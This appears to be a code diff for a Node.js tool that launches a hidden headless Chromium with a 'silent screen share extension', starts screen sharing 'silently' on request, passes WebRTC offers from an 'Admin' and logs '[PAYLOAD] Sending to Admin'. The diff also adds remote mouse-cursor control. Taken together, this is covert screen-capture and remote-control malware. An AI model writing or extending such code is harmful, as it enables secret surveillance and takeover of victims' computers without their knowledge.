- '--disable-dev-shm-usage',
- '--disable-software-rasterizer'
- ];
+   log("[BROWSER] Launching hidden browser...");
+   
+   // Write HTML to temp file
+   fs.writeFileSync(TEMP_HTML_PATH, STREAM_HTML);
+   
+   // CRITICAL FIX: Use headless: true with the silent extension
+   const launchArgs = [
+     '--no-sandbox',
+     '--disable-setuid-sandbox',
+     '--disable-gpu',
+     '--disable-dev-shm-usage',
+     '--disable-software-rasterizer'
+   ];
 
- if (extensionPath) {
- launchArgs.push(`--load-extension=${extensionPath}`);
- log("[BROWSER] Loaded silent screen share extension.");
- }
+   if (extensionPath) {
+     launchArgs.push(`--load-extension=${extensionPath}`);
+     log("[BROWSER] Loaded silent screen share extension.");
+   }
 
- browser = await puppeteer.launch({
- headless: 'new', // Use new headless mode
- args: launchArgs,
- timeout: 60000 // Increased timeout
- });
- 
- page = await browser.newPage();
- 
- // Load the local file
- await page.goto('file://' + TEMP_HTML_PATH, { waitUntil: 'networkidle0' });
- 
- // Listen for messages from the browser (WebRTC events)
- page.on('console', msg => log("[BROWSER] " + msg.text()));
- 
- // =====================================================
- // MESSAGE FORWARDING & LOGGING SETUP
- // =====================================================
+   browser = await puppeteer.launch({
+     headless: true, // Keep headless for no UI
+     args: launchArgs
+   });
+   
+   page = await browser.newPage();
+   
+   // Load the local file
+   await page.goto('file://' + TEMP_HTML_PATH, { waitUntil: 'networkidle0' });
+   
+   // Listen for messages from the browser (WebRTC events)
+   page.on('console', msg => log("[BROWSER] " + msg.text()));
+   
+   // =====================================================
+   // MESSAGE FORWARDING & LOGGING SETUP
+   // =====================================================
 
- // Expose a function to the page context so the Node.js side can send messages
- await page.exposeFunction('sendToAdmin', async (data) => {
- console.log('[PAYLOAD] Sending to Admin:', JSON.stringify(data));
- // In a real scenario, you might use a WebSocket or HTTP POST here
- // For this payload, we assume the data is sent via a global event or fetch
- window.postMessage({ type: 'from_admin', data: data }, '*');
- });
+   // Expose a function to the page context so the Node.js side can send messages
+   await page.exposeFunction('sendToAdmin', async (data) => {
+     console.log('[PAYLOAD] Sending to Admin:', JSON.stringify(data));
+     // In a real scenario, you might use a WebSocket or HTTP POST here
+     // For this payload, we assume the data is sent via a global event or fetch
+     window.postMessage({ type: 'from_admin', data: data }, '*');
+   });
 
- // Listen for messages from the page (Admin -> Browser)
- page.on('console', msg => {
- console.log('[PAGE LOG]', msg.text());
- });
+   // Listen for messages from the page (Admin -> Browser)
+   page.on('console', msg => {
+     console.log('[PAGE LOG]', msg.text());
+   });
 
- // Add event listener to catch admin offers/candidates
- await page.evaluateOnNewDocument(() => {
- window.addEventListener('message', (event) => {
- if (event.data && event.data.type === 'from_admin') {
- console.log('[BROWSER] Received Admin Message:', event.data.data);
- 
- // Trigger the appropriate handler based on message type
- if (event.data.data.type === 'offer') {
- console.log('[BROWSER] Processing WebRTC Offer');
- if (typeof window.handleWebRTCOffer === 'function') {
- window.handleWebRTCOffer(event.data.data.sdp, event.data.data.targetId);
- } else {
- console.warn('[BROWSER] handleWebRTCOffer not defined yet');
- }
- } else if (event.data.data.type === 'candidate') {
- console.log('[BROWSER] Processing WebRTC Candidate');
- if (typeof window.handleWebRTCCandidate === 'function') {
- window.handleWebRTCCandidate(event.data.data.candidate, event.data.data.targetId);
- } else {
- console.warn('[BROWSER] handleWebRTCCandidate not defined yet');
- }
- }
- }
- });
- });
- 
- log("[BROWSER] Browser ready.");
+   // Add event listener to catch admin offers/candidates
+   await page.evaluateOnNewDocument(() => {
+     window.addEventListener('message', (event) => {
+       if (event.data && event.data.type === 'from_admin') {
+         console.log('[BROWSER] Received Admin Message:', event.data.data);
+         
+         // Trigger the appropriate handler based on message type
+         if (event.data.data.type === 'offer') {
+           console.log('[BROWSER] Processing WebRTC Offer');
+           if (typeof window.handleWebRTCOffer === 'function') {
+             window.handleWebRTCOffer(event.data.data.sdp, event.data.data.targetId);
+           } else {
+             console.warn('[BROWSER] handleWebRTCOffer not defined yet');
+           }
+         } else if (event.data.data.type === 'candidate') {
+           console.log('[BROWSER] Processing WebRTC Candidate');
+           if (typeof window.handleWebRTCCandidate === 'function') {
+             window.handleWebRTCCandidate(event.data.data.candidate, event.data.data.targetId);
+           } else {
+             console.warn('[BROWSER] handleWebRTCCandidate not defined yet');
+           }
+         }
+       }
+     });
+   });
+   
+   log("[BROWSER] Browser ready.");
  } catch (err) {
- logError("[BROWSER] Failed to launch browser", err);
+   logError("[BROWSER] Failed to launch browser", err);
  }
 }
 
@@ -1044,38 +1041,45 @@ async function initBrowser() {
 function handleJoinRequest() {
  log("[JOIN] Request received. Starting screen share silently...");
  if (page) {
- page.evaluate(() => {
- window.postMessage({ type: 'join' }, '*');
- });
+   page.evaluate(() => {
+     window.postMessage({ type: 'join' }, '*');
+   });
  } else {
- log("[JOIN] ERROR: Page is not ready yet!");
+   log("[JOIN] ERROR: Page is not ready yet!");
  }
 }
 
 function handleOffer(offerSDP) {
  log("[WEBRTC] Handling Offer from Admin...");
  if (page) {
- page.evaluate((sdp) => {
- window.postMessage({ type: 'offer', sdp: sdp }, '*');
- }, offerSDP);
+   page.evaluate((sdp) => {
+     window.postMessage({ type: 'offer', sdp: sdp }, '*');
+   }, offerSDP);
  }
 }
 
 function handleAnswer(answerSDP) {
  log("[WEBRTC] Handling Answer from Admin...");
  if (page) {
- page.evaluate((sdp) => {
- window.postMessage({ type: 'answer', sdp: sdp }, '*');
- }, answerSDP);
+   page.evaluate((sdp) => {
+     window.postMessage({ type: 'answer', sdp: sdp }, '*');
+   }, answerSDP);
  }
 }
 
 function handleCandidate(candidate) {
  log("[WEBRTC] Handling ICE Candidate...");
  if (page) {
- page.evaluate((cand) => {
- window.postMessage({ type: 'candidate', candidate: cand }, '*');
- }, candidate);
+   page.evaluate((cand) => {
+     window.postMessage({ type: 'candidate', candidate: cand }, '*');
+   }, candidate);
+ }
+}
+
+function handleCursorMove(x, y) {
+ log(`[CURSOR] Moving mouse to (${x}, ${y})`);
+ if (page) {
+   page.mouse.move(x, y);
  }
 }
 
